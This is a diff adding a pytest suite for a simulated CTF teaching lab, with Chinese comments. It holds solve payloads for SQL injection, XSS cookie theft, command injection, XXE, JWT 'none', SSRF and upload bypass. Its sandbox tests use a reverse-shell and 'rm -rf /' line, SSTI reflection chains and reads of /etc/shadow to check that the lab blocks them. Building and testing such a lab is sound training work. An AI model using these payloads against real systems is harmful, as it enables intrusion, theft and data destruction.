@@ -1,0 +1,539 @@
+"""真 CTF 靶场测试。
+
+三件事必须守住：
+1. 每一关都有可复现的标准解法，能真拿到 flag（否则关卡就是死关）。
+2. 沙箱逃不出去：虚拟文件系统碰不到真实磁盘、玩具 shell 不起进程、
+   模板求值拿不到 Python 反射链、SSRF 不发真实连接。
+3. flag 判分严格，答错不泄露答案。
+"""
+
+import os
+import sys
+from urllib.parse import quote
+
+os.environ["DB_DIR"] = "/tmp/ctf-lab-test"
+os.environ["DB_NAME"] = "test.db"
+sys.path.insert(0, os.path.join(os.path.dirname(__file__), ".."))
+os.makedirs("/tmp/ctf-lab-test", exist_ok=True)
+
+import pytest  # noqa: E402
+
+from app.ctf import dispatch, get_hints, list_challenges, reset, submit_flag  # noqa: E402
+from app.ctf.challenges import CHALLENGES, get_challenge, reset_labs  # noqa: E402
+
+
+@pytest.fixture(autouse=True)
+def _clean_labs():
+    reset_labs()
+    yield
+    reset_labs()
+
+
+def _b64u(text: str) -> str:
+    import base64
+
+    return base64.urlsafe_b64encode(text.encode()).rstrip(b"=").decode()
+
+
+NONE_TOKEN = (
+    _b64u('{"alg":"none","typ":"JWT"}') + "." + _b64u('{"user":"guest","role":"admin"}') + "."
+)
+
+MULTIPART = (
+    "------lab\r\n"
+    'Content-Disposition: form-data; name="file"; filename="shell.phtml"\r\n'
+    "Content-Type: image/png\r\n\r\n"
+    "PNG\r\n"
+    "------lab--\r\n"
+)
+
+# (关卡 id, method, path, headers, body, 是否需要二次请求)
+SOLUTIONS = [
+    (
+        "sqli-login",
+        "POST",
+        "/login",
+        {"Content-Type": "application/x-www-form-urlencoded"},
+        "username=' OR '1'='1' -- &password=",
+        False,
+    ),
+    (
+        "sqli-union",
+        "GET",
+        "/product?id=-1 UNION SELECT id,name,value FROM secrets",
+        {},
+        "",
+        False,
+    ),
+    ("idor-order", "GET", "/api/orders/1004", {"X-User-Id": "1001"}, "", False),
+    ("path-traversal", "GET", "/download?file=../../secret/flag.txt", {}, "", False),
+    (
+        "cmd-injection",
+        "POST",
+        "/tools/ping",
+        {"Content-Type": "application/x-www-form-urlencoded"},
+        "ip=127.0.0.1;cat secret/flag.txt",
+        False,
+    ),
+    (
+        "xss-reflect",
+        "GET",
+        "/report?url=" + quote('<img src=x onerror="fetch(\'/collect?c=\'+document.cookie)">'),
+        {},
+        "",
+        False,
+    ),
+    ("ssti-template", "GET", "/greet?name=" + quote("{{flag}}"), {}, "", False),
+    (
+        "weak-password",
+        "POST",
+        "/admin/login",
+        {"Content-Type": "application/x-www-form-urlencoded"},
+        "username=admin&password=P%40ssw0rd",
+        False,
+    ),
+    ("source-leak", "GET", "/backup.zip", {}, "", False),
+    ("jwt-none", "GET", "/admin", {"Authorization": "Bearer " + NONE_TOKEN}, "", False),
+    (
+        "ssrf-internal",
+        "GET",
+        "/fetch?url=http://127.0.0.1:8080/internal/flag",
+        {},
+        "",
+        False,
+    ),
+    (
+        "logic-price",
+        "POST",
+        "/checkout",
+        {"Content-Type": "application/x-www-form-urlencoded"},
+        "item=x&price=-100&qty=1",
+        False,
+    ),
+    (
+        "upload-bypass",
+        "POST",
+        "/upload",
+        {"Content-Type": "multipart/form-data; boundary=----lab"},
+        MULTIPART,
+        True,
+    ),
+    (
+        "xxe-import",
+        "POST",
+        "/import",
+        {"Content-Type": "application/xml"},
+        '<?xml version="1.0"?><!DOCTYPE data [<!ENTITY xxe SYSTEM '
+        '"file:///secret/flag.txt">]><data><user>&xxe;</user></data>',
+        False,
+    ),
+]
+
+
+# ---------------------------------------------------------------- 关卡元数据
+
+
+def test_challenge_count_and_unique_ids():
+    ids = [c.id for c in CHALLENGES]
+    assert len(ids) == 14
+    assert len(set(ids)) == 14
+
+
+def test_every_challenge_has_teaching_fields():
+    for c in CHALLENGES:
+        assert c.title and c.brief and c.objective and c.lesson
+        assert len(c.hints) >= 3, c.id
+        assert c.starter.get("path"), c.id
+        assert c.difficulty in {"入门", "进阶", "高级"}, c.id
+
+
+def test_public_view_hides_flag():
+    for item in list_challenges():
+        assert "flag" not in item
+        assert "lesson" not in item
+        assert item["flag_prefix"] == "FLAG{"
+
+
+def test_solution_table_covers_every_challenge():
+    covered = {row[0] for row in SOLUTIONS}
+    assert covered == {c.id for c in CHALLENGES}
+
+
+# ---------------------------------------------------------------- 每关都能打通
+
+
+@pytest.mark.parametrize("cid,method,path,headers,body,second", SOLUTIONS)
+def test_level_is_solvable(cid, method, path, headers, body, second):
+    challenge = get_challenge(cid)
+    response = dispatch(cid, method=method, path=path, headers=headers, body=body)
+    if second and challenge.flag not in response.body:
+        response = dispatch(cid, method="GET", path="/uploads/shell.phtml")
+    assert challenge.flag in response.body, f"{cid} 标准解法没拿到 flag：{response.body[:200]}"
+
+
+@pytest.mark.parametrize("cid,method,path,headers,body,second", SOLUTIONS)
+def test_starting_request_is_harmless(cid, method, path, headers, body, second):
+    """每关给的起始请求本身不应该直接带出 flag（否则等于送答案）。"""
+    challenge = get_challenge(cid)
+    starter = challenge.starter
+    response = dispatch(
+        cid,
+        method=starter.get("method", "GET"),
+        path=starter.get("path", "/"),
+        headers=starter.get("headers", {}),
+        body=starter.get("body", ""),
+    )
+    assert challenge.flag not in response.body, f"{cid} 的起始请求就泄露了答案"
+
+
+# ---------------------------------------------------------------- flag 判分
+
+
+def test_submit_flag_correct_and_wrong():
+    challenge = get_challenge("idor-order")
+    assert submit_flag("idor-order", challenge.flag)["correct"] is True
+    assert submit_flag("idor-order", " FLAG{wrong} ")["correct"] is False
+    wrong = submit_flag("idor-order", "FLAG{wrong}")
+    assert wrong["flag"] == ""  # 答错不回显答案
+    assert submit_flag("idor-order", challenge.flag)["flag"] == challenge.flag
+
+
+def test_submit_flag_unknown_challenge():
+    from app.ctf.engine import CtfError
+
+    with pytest.raises(CtfError):
+        submit_flag("no-such-level", "FLAG{x}")
+
+
+def test_hints_are_graded():
+    first = get_hints("sqli-login", 1)
+    assert len(first["hints"]) == 1 and first["has_more"] is True
+    full = get_hints("sqli-login", 99)
+    assert len(full["hints"]) == get_challenge("sqli-login").hints.__len__()
+    assert full["has_more"] is False
+    assert get_hints("sqli-login", 0)["hints"] == []
+
+
+# ---------------------------------------------------------------- 沙箱不可逃逸
+
+
+def test_path_traversal_cannot_read_real_disk(tmp_path):
+    sentinel = tmp_path / "ctf_sentinel.txt"
+    sentinel.write_text("REAL_DISK_SENTINEL_VALUE_9f3a", encoding="utf-8")
+    real = str(sentinel).replace("\\", "/")
+
+    attempts = [
+        real,
+        "../" * 12 + real.lstrip("/"),
+        quote(real),
+        "....//" * 6 + "etc/hosts",
+        "/etc/shadow",
+    ]
+    for attempt in attempts:
+        response = dispatch(
+            "path-traversal", method="GET", path="/download?file=" + quote(attempt)
+        )
+        assert "REAL_DISK_SENTINEL_VALUE_9f3a" not in response.body, attempt
+
+
+def test_traversal_only_serves_virtual_files():
+    """穿越到 etc/passwd 拿到的是关卡预置的假文件，不是真实 /etc/passwd。"""
+    response = dispatch(
+        "path-traversal", method="GET", path="/download?file=../../etc/passwd"
+    )
+    assert "www-data" in response.body
+    assert "root:x:0:0:root:/root:/bin/bash" in response.body
+
+
+def test_command_injection_never_reads_real_disk(tmp_path):
+    sentinel = tmp_path / "cmd_sentinel.txt"
+    sentinel.write_text("CMD_SENTINEL_4b7c", encoding="utf-8")
+    real = str(sentinel).replace("\\", "/")
+    response = dispatch(
+        "cmd-injection",
+        method="POST",
+        path="/tools/ping",
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body="ip=1.1.1.1;cat " + quote(real),
+    )
+    assert "CMD_SENTINEL_4b7c" not in response.body
+
+
+def test_command_injection_blocks_dangerous_binaries():
+    response = dispatch(
+        "cmd-injection",
+        method="POST",
+        path="/tools/ping",
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+        body="ip=1.1.1.1;rm -rf /;nc -e /bin/sh 1.2.3.4 4444",
+    )
+    assert "command not found" in response.body
+
+
+def test_ssti_blocks_reflection_chain():
+    for expr in (
+        "{{__import__('os').popen('id').read()}}",
+        "{{''.__class__.__mro__}}",
+        "{{self.__init__.__globals__}}",
+    ):
+        response = dispatch(
+            "ssti-template", method="GET", path="/greet?name=" + quote(expr)
+        )
+        assert "unsafe expression" in response.body, expr
+        # 报错文本本身不能把表达式求值结果带出来
+        assert "uid=" not in response.body
+
+
+def test_ssti_without_builtins_cannot_open_files():
+    response = dispatch(
+        "ssti-template", method="GET", path="/greet?name=" + quote('{{open("/etc/passwd").read()}}')
+    )
+    assert "root:x:0:0" not in response.body
+
+
+def test_no_real_network_during_any_level(monkeypatch):
+    """所有关卡跑一遍，期间任何 socket 连接都算失败。"""
+    import socket
+
+    def _boom(*args, **kwargs):
+        raise AssertionError("靶场发起了真实网络连接")
+
+    monkeypatch.setattr(socket, "socket", _boom)
+    monkeypatch.setattr(socket, "create_connection", _boom)
+
+    for cid, method, path, headers, body, second in SOLUTIONS:
+        dispatch(cid, method=method, path=path, headers=headers, body=body)
+        if second:
+            dispatch(cid, method="GET", path="/uploads/shell.phtml")
+
+
+def test_ssrf_only_reaches_virtual_internal():
+    external = dispatch(
+        "ssrf-internal",
+        method="GET",
+        path="/fetch?url=http://169.254.169.254/latest/meta-data/",
+    )
+    assert external.status == 502
+    assert "ami-id" not in external.body
+
+    internal = dispatch(
+        "ssrf-internal", method="GET", path="/fetch?url=http://127.0.0.1:8080/"
+    )
+    assert "内网运维面板" in internal.body
+
+
+# ---------------------------------------------------------------- 状态与边界
+
+
+def test_upload_state_persists_across_requests():
+    challenge = get_challenge("upload-bypass")
+    upload = dispatch(
+        "upload-bypass",
+        method="POST",
+        path="/upload",
+        headers={"Content-Type": "multipart/form-data; boundary=----lab"},
+        body=MULTIPART,
+    )
+    assert upload.status == 200
+    fetched = dispatch("upload-bypass", method="GET", path="/uploads/shell.phtml")
+    assert challenge.flag in fetched.body
+
+
+def test_upload_blocks_php_extension():
+    body = MULTIPART.replace("shell.phtml", "shell.php")
+    response = dispatch(
+        "upload-bypass",
+        method="POST",
+        path="/upload",
+        headers={"Content-Type": "multipart/form-data; boundary=----lab"},
+        body=body,
+    )
+    assert response.status == 403
+
+
+def test_upload_blocks_non_image_content_type():
+    body = MULTIPART.replace("image/png", "application/x-php")
+    response = dispatch(
+        "upload-bypass",
+        method="POST",
+        path="/upload",
+        headers={"Content-Type": "multipart/form-data; boundary=----lab"},
+        body=body,
+    )
+    assert response.status == 403
+
+
+def test_reset_clears_upload_state():
+    dispatch(
+        "upload-bypass",
+        method="POST",
+        path="/upload",
+        headers={"Content-Type": "multipart/form-data; boundary=----lab"},
+        body=MULTIPART,
+    )
+    reset("upload-bypass")
+    assert dispatch("upload-bypass", method="GET", path="/uploads/shell.phtml").status == 404
+
+
+def test_oversized_body_rejected():
+    from app.ctf.engine import MAX_BODY, CtfError
+
+    with pytest.raises(CtfError):
+        dispatch("xxe-import", method="POST", path="/import", body="x" * (MAX_BODY + 1))
+
+
+def test_unknown_level_raises():
+    from app.ctf.engine import CtfError
+
+    with pytest.raises(CtfError):
+        dispatch("no-such-level", method="GET", path="/")
+
+
+def test_unknown_path_returns_404():
+    response = dispatch("idor-order", method="GET", path="/nothing-here")
+    assert response.status == 404
+
+
+# ---------------------------------------------------------------- API
+
+
+def _client():
+    from fastapi.testclient import TestClient
+
+    import main
+
+    main.init_db()
+    return TestClient(main.app)
+
+
+def _auth_headers(client) -> dict:
+    creds = {"username": "ctfplayer", "password": "ctfpass123"}
+    resp = client.post("/api/login", json=creds)
+    if resp.status_code != 200:
+        client.post(
+            "/api/register",
+            json={**creds, "email": "ctfplayer@example.com"},
+        )
+        resp = client.post("/api/login", json=creds)
+    assert resp.status_code == 200, resp.text
+    return {"Authorization": "Bearer " + resp.json()["token"]}
+
+
+def test_api_requires_login():
+    client = _client()
+    assert client.get("/api/ctf/challenges").status_code in (401, 403)
+
+
+def test_api_challenges_and_send():
+    client = _client()
+    headers = _auth_headers(client)
+
+    listing = client.get("/api/ctf/challenges", headers=headers)
+    assert listing.status_code == 200
+    body = listing.json()["data"]
+    assert len(body["challenges"]) == 14
+    assert body["stats"]["total"] == 14
+
+    sent = client.post(
+        "/api/ctf/send",
+        headers=headers,
+        json={
+            "challenge_id": "idor-order",
+            "method": "GET",
+            "path": "/api/orders/1004",
+            "headers": {"X-User-Id": "1001"},
+            "body": "",
+        },
+    )
+    assert sent.status_code == 200
+    data = sent.json()["data"]
+    assert data["status"] == 200
+    assert get_challenge("idor-order").flag in data["body"]
+    assert data["flags"] == [get_challenge("idor-order").flag]
+
+
+def test_api_submit_and_progress():
+    client = _client()
+    headers = _auth_headers(client)
+    flag = get_challenge("logic-price").flag
+
+    wrong = client.post(
+        "/api/ctf/submit",
+        headers=headers,
+        json={"challenge_id": "logic-price", "flag": "FLAG{nope}"},
+    )
+    assert wrong.status_code == 200
+    assert wrong.json()["data"]["correct"] is False
+
+    right = client.post(
+        "/api/ctf/submit",
+        headers=headers,
+        json={"challenge_id": "logic-price", "flag": flag},
+    )
+    assert right.status_code == 200
+    assert right.json()["data"]["correct"] is True
+
+    progress = client.get("/api/ctf/progress", headers=headers)
+    assert progress.status_code == 200
+    data = progress.json()["data"]
+    assert "logic-price" in data["solved"]
+    assert data["total"] == 14
+
+
+def test_api_hints_endpoint():
+    client = _client()
+    headers = _auth_headers(client)
+    resp = client.get(
+        "/api/ctf/hints", headers=headers, params={"challenge_id": "ssrf-internal", "level": 2}
+    )
+    assert resp.status_code == 200
+    data = resp.json()["data"]
+    assert len(data["hints"]) == 2
+    assert data["has_more"] is True
+
+
+def test_api_send_rejects_oversized_body():
+    client = _client()
+    headers = _auth_headers(client)
+    resp = client.post(
+        "/api/ctf/send",
+        headers=headers,
+        json={"challenge_id": "xxe-import", "method": "POST", "path": "/import", "body": "x" * 70000},
+    )
+    assert resp.status_code == 400
+
+
+def test_api_unknown_challenge_404():
+    client = _client()
+    headers = _auth_headers(client)
+    resp = client.post(
+        "/api/ctf/send",
+        headers=headers,
+        json={"challenge_id": "nope", "method": "GET", "path": "/"},
+    )
+    assert resp.status_code == 404
+
+
+def test_ctf_endpoints_have_their_own_rate_limit():
+    """靶场是高频试 payload 的场景，不能被 /api/ 的通用配额卡到 429。"""
+    from app.core.rate_limiter import RateLimiter
+
+    limiter = RateLimiter()
+    for path in ("/api/ctf/send", "/api/ctf/submit", "/api/ctf/hints"):
+        rule = limiter.get_rule(path)
+        assert rule is not None
+        assert rule.path_prefix == "/api/ctf/"
+        assert rule.requests_per_minute >= 120
+        assert rule.burst >= 30
+
+
+def test_ctf_rate_limit_allows_a_solving_session():
+    """连续打 14 关（每关至少 2 个请求）不该被限流。"""
+    import asyncio
+
+    from app.core.rate_limiter import RateLimiter
+
+    limiter = RateLimiter()
+    for _ in range(60):
+        allowed, _headers = asyncio.run(limiter.check("/api/ctf/send", "127.0.0.1"))
+        assert allowed, "靶场请求被限流拦截"
